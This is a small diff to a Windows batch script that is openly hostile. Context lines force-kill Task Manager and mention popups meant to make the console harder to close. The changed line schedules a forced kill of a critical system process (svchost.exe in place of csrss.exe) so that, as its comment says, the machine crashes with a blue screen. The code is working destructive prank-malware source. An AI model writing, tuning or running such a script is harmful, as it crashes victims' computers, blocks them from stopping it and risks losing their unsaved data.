@@ -52,7 +52,7 @@ taskkill /f /im taskmgr.exe
 
 REM svchost kill timer so it BSOD
 
-start "" cmd /c "timeout /t 20 >nul & taskkill /f /im csrss.exe"
+start "" cmd /c "timeout /t 20 >nul & taskkill /f /im svchost.exe"
 
 REM Annoying popups so its harder to close the console window
 
